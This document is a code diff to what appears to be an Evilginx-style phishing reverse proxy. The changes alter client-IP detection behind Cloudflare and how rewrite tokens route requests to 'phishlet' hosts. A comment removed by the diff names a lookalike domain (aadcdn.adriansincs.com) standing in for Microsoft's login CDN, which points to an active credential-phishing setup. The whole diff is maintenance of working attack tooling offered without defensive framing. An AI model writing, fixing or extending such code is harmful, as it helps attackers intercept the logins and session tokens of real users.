@@ -203,11 +203,18 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 			from_ip := strings.SplitN(req.RemoteAddr, ":", 2)[0]
 
-			proxyHeaders := []string{"X-Forwarded-For", "X-Real-IP", "X-Client-IP", "Connecting-IP", "True-Client-IP", "Client-IP"}
+			// Resolve the real client IP behind a proxy chain.
+			// CF-Connecting-IP is Cloudflare's canonical single-IP header;
+			// X-Forwarded-For is a comma-separated list "<client>, <edge>, ..."
+			// so we take the first (leftmost) entry and only THEN strip a port.
+			proxyHeaders := []string{"CF-Connecting-IP", "X-Forwarded-For", "X-Real-IP", "X-Client-IP", "True-Client-IP", "Client-IP"}
 			for _, h := range proxyHeaders {
 				origin_ip := req.Header.Get(h)
 				if origin_ip != "" {
-					from_ip = strings.SplitN(origin_ip, ":", 2)[0]
+					if idx := strings.Index(origin_ip, ","); idx >= 0 {
+						origin_ip = origin_ip[:idx]
+					}
+					from_ip = strings.TrimSpace(strings.SplitN(origin_ip, ":", 2)[0])
 					break
 				}
 			}
@@ -239,13 +246,9 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 			if strings.HasPrefix(req.URL.Path, "/r/") {
 				if orig, ok := p.resolveRewriteToken(req.URL.Path[3:]); ok {
 					if u, err := url.Parse(orig); err == nil {
-						// Token stores the URL as the rewriter saw it. Convert the
-						// original host (aadcdn.msftauth.net) to the phish host
-						// (aadcdn.adriansincs.com) so getPhishletByPhishHost still
-						// resolves and replaceHostWithOriginal routes the outbound
-						// request to the right upstream. If it is already a phish
-						// host, replaceHostWithPhished is a no-op and the host is
-						// preserved.
+						// Token stores the path+query as the rewriter saw it; the
+						// host the browser is already on stays as req.Host, so
+						// the request continues to the correct phishlet host.
 						if phish_host, ok := p.replaceHostWithPhished(u.Host); ok {
 							req.Host = phish_host
 							req.URL.Host = phish_host
